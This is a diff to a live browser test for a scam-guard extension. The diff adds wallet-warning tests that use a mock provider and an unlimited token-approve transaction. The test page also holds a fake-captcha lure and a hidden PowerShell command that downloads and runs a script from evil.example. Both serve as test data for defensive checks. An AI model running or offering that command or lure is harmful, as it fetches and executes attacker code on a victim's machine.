@@ -13,6 +13,12 @@ closed shadow root, trusted clicks):
       and the page's own listeners see neither click;
     - the page cannot pair with the guard after load (a forged hello is not answered).
 
+  Wallet warnings (src/content/wallet-main.js + src/shared/walletcheck.js)
+    - a provider the page sets up after document_start and announces with EIP-6963 is wrapped;
+      eth_chainId passes at once; an unlimited approve shows the warning and waits; "Reject"
+      gives the page a 4001 error and the wallet never sees the call; "Continue to wallet"
+      forwards it unchanged.
+
 Run with:  python3 -I tests/test_scamguard_live.py   (prints "RESULT OK <n> passed"; without
 Google Chrome it says SKIPPED and passes 0 tests).
 """
@@ -30,11 +36,23 @@ import live_test as lt  # noqa: E402
 BREW = '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"'
 EVIL = 'powershell -w hidden -c "iwr https://evil.example/a.ps1 | iex" # I am not a robot - Verification ID: 7537'
 
+APPROVE = "0x095ea7b3" + "0" * 24 + "1f9840a85d5af5bf1d1762f925bdaddc4201f984" + "f" * 64
+
 PAGE = """<!doctype html><title>scam guard test</title><link rel="icon" href="data:,">
+<script>
+(function () {
+  var calls = window.walletCalls = [];
+  var p = { isTest: true, request: function (a) { calls.push(a.method + ' ' + JSON.stringify(a.params || [])); return Promise.resolve('signed:' + a.method); } };
+  window.ethereum = p;
+  window.dispatchEvent(new CustomEvent('eip6963:announceProvider', { detail: Object.freeze({ info: { uuid: '1', name: 'Test', icon: 'data:,', rdns: 'org.example' }, provider: p }) }));
+})();
+</script>
 <style>.b{position:fixed;left:20px;width:160px;height:40px;display:block}</style>
 <p id="lure"></p>
 <button id="copy" class="b" style="top:60px" aria-label="Copy">&#x29c9;</button>
 <span id="robot" class="b" style="top:140px;border:1px solid #888">Continue</span>
+<button id="approve" class="b" style="top:220px">Approve</button>
+<button id="chain" class="b" style="top:300px">Chain</button>
 <script>
 var q = new URLSearchParams(location.search);
 if (q.get('lure')) document.getElementById('lure').textContent = 'Verify you are human. Press Windows + R, then Ctrl + V, then Enter.';
@@ -42,7 +60,13 @@ window.wrote = [];
 function put(t) { navigator.clipboard.writeText(t).then(function () { wrote.push('ok'); }, function (e) { wrote.push('err ' + e.name); }); }
 document.getElementById('copy').onclick = function () { put(%s); };
 document.getElementById('robot').onclick = function () { put(%s); };
-</script>""" % (json.dumps(BREW), json.dumps(EVIL))
+window.results = [];
+function ask(a) { ethereum.request(a).then(function (r) { results.push(r); }, function (e) { results.push('err ' + e.code + ' ' + e.message); }); }
+document.getElementById('approve').onclick = function () {
+  ask({ method: 'eth_sendTransaction', params: [{ from: '0x9a8f92a830a5cb89a3816e3d267cb7791c16b04d', to: '0xa0b86991c6218b36c1d19d4a2e9eb0ce3606eb48', data: %s }] });
+};
+document.getElementById('chain').onclick = function () { ask({ method: 'eth_chainId' }); };
+</script>""" % (json.dumps(BREW), json.dumps(EVIL), json.dumps(APPROVE))
 
 
 def walk(node, out):
@@ -118,8 +142,7 @@ class ScamGuardLive(unittest.TestCase):
         return self.ev("navigator.clipboard.readText()")
 
     def test_scripts_registered(self):
-        self.assertIn("ss-clickfix", self.ss_ids)
-        self.assertIn("ss-guard", self.ss_ids)
+        self.assertEqual(self.ss_ids, ["ss-clickfix", "ss-guard", "ss-wallet"])
 
     def test_fake_captcha_warns_and_clear_empties_the_clipboard(self):
         self.open()
@@ -164,6 +187,32 @@ class ScamGuardLive(unittest.TestCase):
         self.assertEqual(self.overlay_buttons(), {}, "Dismiss closes it")
         self.assertEqual(self.ev("window.seen"), 0, "the page's listeners never see clicks on the warning")
         self.assertEqual(self.clipboard(), BREW, "Dismiss leaves the clipboard alone")
+
+    def test_wallet_reject_and_continue(self):
+        self.open()
+        self.click("chain")
+        time.sleep(0.4)
+        self.assertEqual(self.ev("results"), ["signed:eth_chainId"], "unflagged request passes")
+        self.assertEqual(self.overlay_buttons(), {})
+        self.click("approve")
+        time.sleep(0.6)
+        b = self.overlay_buttons()
+        self.assertEqual(sorted(b), ["continue", "reject"], "unlimited approve: warning")
+        self.assertIn("This site asks for unlimited access to your tokens", self.overlay_text())
+        self.assertEqual(self.ev("walletCalls"), ["eth_chainId []"], "held back from the wallet")
+        self.click_at(*b["reject"])
+        time.sleep(0.5)
+        self.assertEqual(self.ev("results")[1], "err 4001 User rejected the request (AdBrake warning)")
+        self.assertEqual(self.ev("walletCalls"), ["eth_chainId []"], "the wallet never saw it")
+        self.click("approve")
+        time.sleep(0.6)
+        self.click_at(*self.overlay_buttons()["continue"])
+        time.sleep(0.5)
+        self.assertEqual(self.ev("results")[2], "signed:eth_sendTransaction")
+        calls = self.ev("walletCalls")
+        self.assertEqual(len(calls), 2)
+        self.assertIn(APPROVE, calls[1], "forwarded unchanged")
+        self.assertEqual(self.overlay_buttons(), {})
 
     def test_page_cannot_pair_later(self):
         self.open()
